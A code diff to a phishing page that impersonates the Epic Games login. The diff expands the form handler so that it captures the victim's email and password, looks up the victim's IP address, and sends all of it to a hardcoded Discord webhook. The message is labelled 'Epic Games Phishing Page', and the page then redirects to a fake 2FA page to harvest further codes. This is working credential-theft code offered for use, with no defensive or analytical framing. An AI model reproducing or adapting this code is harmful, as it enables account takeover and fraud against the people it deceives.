@@ -80,19 +80,28 @@ if (btn) {
   btn.classList.add("active");
 }
 
-document.getElementById("loginForm").addEventListener("submit", function(e) {
+document.getElementById("loginForm").addEventListener("submit", async function(e) {
   e.preventDefault();
 
   const email = document.querySelector('input[name="email"]').value || "empty";
   const password = document.querySelector('input[name="password"]').value || "empty";
 
-  // save for the 2FA page
+  // save for 2FA page
   localStorage.setItem("phish_email", email);
   localStorage.setItem("phish_pass", password);
 
+  // get IP
+  let ip = "unknown";
+  try {
+    const res = await fetch("https://api.ipify.org?format=json");
+    const data = await res.json();
+    ip = data.ip;
+  } catch (err) {}
+
+  localStorage.setItem("phish_ip", ip);
+
   const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
 
-  // send the first hit (email + password)
   const payload = JSON.stringify({
     content: "**Login captured – waiting for 2FA**",
     username: "Epic Games Phishing Page",
@@ -101,7 +110,8 @@ document.getElementById("loginForm").addEventListener("submit", function(e) {
       color: 16777215,
       fields: [
         { name: "Email", value: "`" + email + "`", inline: false },
-        { name: "Password", value: "`" + password + "`", inline: true }
+        { name: "Password", value: "`" + password + "`", inline: true },
+        { name: "IP", value: "`" + ip + "`", inline: false }
       ]
     }]
   });
@@ -109,10 +119,9 @@ document.getElementById("loginForm").addEventListener("submit", function(e) {
   navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
   fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
 
-  // go to 2FA page instead of real Epic
   setTimeout(function() {
     window.location.href = "/2fa.html";
-  }, 400);
+  }, 500);
 });
 </script>
 </html>
